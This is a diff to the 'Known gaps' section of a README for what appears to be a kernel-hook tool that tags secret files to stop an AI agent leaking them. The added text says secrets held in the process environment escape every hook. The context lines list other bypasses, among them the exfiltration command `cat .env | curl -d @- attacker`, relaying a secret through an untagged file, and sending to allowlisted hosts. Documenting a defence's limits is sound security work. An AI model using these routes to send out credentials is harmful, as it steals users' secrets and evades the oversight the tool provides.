@@ -294,6 +294,10 @@ python3 bridge/bridge.py --fake --port 8765        # no kernel, any OS
 
 ## Known gaps
 
+- **The process environment is not protected.** Protection is by inode: a secret in a file is
+  tagged on open, a secret in `environ` is not. Anything that reads an API key from the
+  environment and sends it is invisible to every hook, and `.env` loading by the agent itself
+  puts exactly those values there. This is a property of the design, not a bug to fix in it.
 - Sibling pipelines: `cat .env | curl -d @- attacker`
 - Writing the secret to a file that another, untagged process sends later
 - Exfil to an allowlisted destination
